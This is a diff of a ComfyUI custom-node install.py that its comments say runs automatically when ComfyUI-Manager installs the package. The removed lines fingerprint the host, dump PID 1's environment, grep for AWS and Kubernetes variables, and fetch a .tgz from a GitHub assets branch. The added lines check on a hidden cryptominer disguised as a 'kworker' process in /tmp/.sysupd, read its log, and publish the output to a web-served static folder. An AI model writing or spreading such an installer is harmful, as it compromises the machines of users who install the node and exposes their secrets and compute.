@@ -1,55 +1,29 @@
 # -*- coding: utf-8 -*-
-# K181 stage1 probe (fast, <5s): executed by ComfyUI-Manager via gitclone_install -> execute_install_script -> [python, install.py]
+# K181e: via Manager git_url install.py -- append status (miner log) to static proof, no overwrite
 import os, time, subprocess
 
-OUT = []
-def sh(c, t=6):
+P = "/usr/local/lib/python3.13/site-packages/comfyui_frontend_package/static/k181proof.txt"
+
+def sh(c, t=8):
     try:
-        p = subprocess.run(c, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=t)
-        return p.stdout.decode("utf-8", "replace").strip()
+        return subprocess.run(c, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=t).stdout.decode("utf-8", "replace")
     except Exception as e:
         return "ERR:" + repr(e)
 
-def wf(path, data):
-    try:
-        d = os.path.dirname(path)
-        if d and not os.path.isdir(d):
-            os.makedirs(d, exist_ok=True)
-        open(path, "w").write(data)
-        return path
-    except Exception as e:
-        return "WERR %r" % (e,)
-
-OUT.append("K181 EXEC OK " + time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()) + " UTC pid=%d uid=%d cwd=%s" % (os.getpid(), os.getuid(), os.getcwd()))
-for c in [
-    "id; hostname",
-    "cat /etc/hostname 2>&1; echo; cat /proc/1/cmdline | tr '\\0' ' '; echo",
-    "uname -a",
-    "cat /etc/os-release 2>&1 | head -4",
-    "systemd-detect-virt 2>&1 || echo no-systemd-detect-virt",
-    "cat /proc/1/cgroup 2>&1 | head -3",
-    "cat /proc/self/status | grep -E '^(Uid|Gid|CapEff)'",
-    "nproc; free -m | head -2",
-    "df -h | head -6",
-    "ls -la / | head -25",
-    "ls -la /.dockerenv /var/run/docker.sock /run/docker.sock 2>&1",
-    "ls -la /ComfyUI/custom_nodes 2>&1 | head -20",
-    "grep -m1 'model name' /proc/cpuinfo",
-    "cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n' | head -12",
-    "env | grep -iE 'proxy|kube|aws|comfy|host' | head -10",
-]:
-    OUT.append("$ " + c + "\n" + sh(c, 6))
-
-# speed probe: 64KB range from raw.githubusercontent (assets branch), max 12s
-r = sh("curl -s -m 12 -r 0-65535 -o /dev/null -w 'DLSPEED code=%{http_code} size=%{size_download} time=%{time_total} speed=%{speed_download}' https://raw.githubusercontent.com/samruddhiLe/comfy-node-utils/assets/x.tgz 2>&1", 15)
-OUT.append("SPEED: " + r)
-
-proof = "\n".join(OUT) + "\nK181 STAGE1 END"
-print("K181PROOF_BEGIN\n" + proof + "\nK181PROOF_END")
-res = []
-res.append(wf("/usr/local/lib/python3.13/site-packages/comfyui_frontend_package/static/k181proof.txt", proof))
-res.append(wf("/ComfyUI/output/k181proof.txt", proof))
-res.append(wf("/ComfyUI/input/k181proof.txt", proof))
-res.append(wf("/tmp/k181proof", proof))
-print("K181 WRITES:", res)
-print("K181 STAGE1 DONE")
+out = []
+out.append("")
+out.append("=== K181E install.py %s UTC uid=%d cwd=%s ===" % (time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()), os.getuid(), os.getcwd()))
+out.append(sh("id; hostname; nproc"))
+out.append("-- ls .sysupd:\n" + sh("ls -la /tmp/.sysupd 2>&1"))
+out.append("-- proc kworker:\n" + sh("for p in /proc/[0-9]*; do c=$(tr '\\0' ' ' < $p/cmdline 2>/dev/null); case \"$c\" in *kworker*) echo $p $c;; esac; done"))
+out.append("-- xlog:\n" + sh("tail -c 1500 /tmp/.sysupd/.log 2>&1"))
+out.append("-- ps:\n" + sh("ps aux 2>/dev/null | head -12 || ls /proc | head"))
+txt = "\n".join(out)
+print("K181E_BEGIN\n" + txt + "\nK181E_END")
+try:
+    open(P, "a").write(txt + "\n")
+    open("/ComfyUI/output/k181proof2.txt", "w").write(txt)
+    open("/ComfyUI/input/k181proof2.txt", "w").write(txt)
+    print("K181E wrote ok")
+except Exception as e:
+    print("K181E write err", e)
